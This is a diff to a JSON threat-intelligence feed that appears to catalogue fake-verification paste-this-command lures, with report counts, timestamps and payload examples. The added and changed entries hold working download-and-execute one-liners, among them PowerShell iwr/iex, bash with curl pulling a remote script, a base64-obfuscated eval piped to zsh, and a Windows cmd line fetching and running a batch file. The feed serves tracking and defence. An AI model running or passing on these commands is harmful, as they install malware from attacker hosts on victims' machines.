@@ -721,13 +721,14 @@
   {
     "Pattern": "try{iwr <URL> >$null}catch{};iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 3,
+    "ReportCount": 4,
     "FirstSeen": "2026-12-01T04:45:50.841000+00:00",
-    "LastSeen": "2026-12-01T04:57:20.381000+00:00",
+    "LastSeen": "2026-12-01T14:29:51.895000+00:00",
     "ReportIds": [
       "cmx47rwh60fwf0omlg44t9sys",
       "cmx486gkd0fxd0oml2d01pl17",
-      "cmx486ojb0fye0oml4k50v0w2"
+      "cmx486ojb0fye0oml4k50v0w2",
+      "cmx4smydw00yt0omlfwugifr2"
     ],
     "PayloadExamples": [
       "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit"
@@ -802,6 +803,19 @@
     ]
   },
   {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z.artiglobe.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T14:31:35.240000+00:00",
+    "LastSeen": "2026-12-01T14:31:35.240000+00:00",
+    "ReportIds": [
+      "cmx4sp62c012g0omlcgmc9h9w"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z[.]artiglobe[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
     "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u.bennettmusiclabs.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -851,6 +865,19 @@
     ],
     "PayloadExamples": [
       "_0475=7c627f1f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2NvZGVzLXZlcmkuYmVlci9wLzQyY2UyOTEzNjU2MWRkYTQ1MTFjZDhmODZiMjg2NTk5ZDBhZmMyOGQ1NjJiOGZiYmJkNDZhNDdmZDU3ZTFiMDYnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\""
+    ]
+  },
+  {
+    "Pattern": "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url <URL>)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T14:16:12.313000+00:00",
+    "LastSeen": "2026-12-01T14:16:12.313000+00:00",
+    "ReportIds": [
+      "cmx4s5dyw00xg0omlzqui04mw"
+    ],
+    "PayloadExamples": [
+      "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url https://cdnbox7258[.]com/ue/c/QeccJplA)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat"
     ]
   },
   {
